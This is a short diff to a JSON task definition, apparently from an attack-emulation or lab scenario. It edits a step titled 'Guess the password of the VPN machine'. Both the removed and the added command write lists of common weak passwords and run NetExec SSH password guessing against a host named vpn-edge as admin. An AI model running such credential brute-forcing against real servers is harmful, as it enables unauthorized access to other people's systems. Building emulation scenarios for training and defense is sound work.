@@ -3,7 +3,7 @@
     {
       "title": "Guess the password of the VPN machine",
       "on_node": "affiliate",
-      "command": "printf '%s\\n' 123456 password vpn2024 welcome root fortinet admin > /tmp/words.txt; nxc ssh vpn-edge -u admin -p /tmp/words.txt | tee /tmp/guess.txt",
+      "command": "printf '%s\\n' 123456 password letmein vpn2024 qwerty > /tmp/words1.txt; printf '%s\\n' welcome root changeme fortinet cisco admin > /tmp/words2.txt; for w in 1 2; do nxc ssh vpn-edge -u admin -p /tmp/words$w.txt; done | tee /tmp/guess.txt",
       "verify": {
         "kind": "exec",
         "on_node": "affiliate",
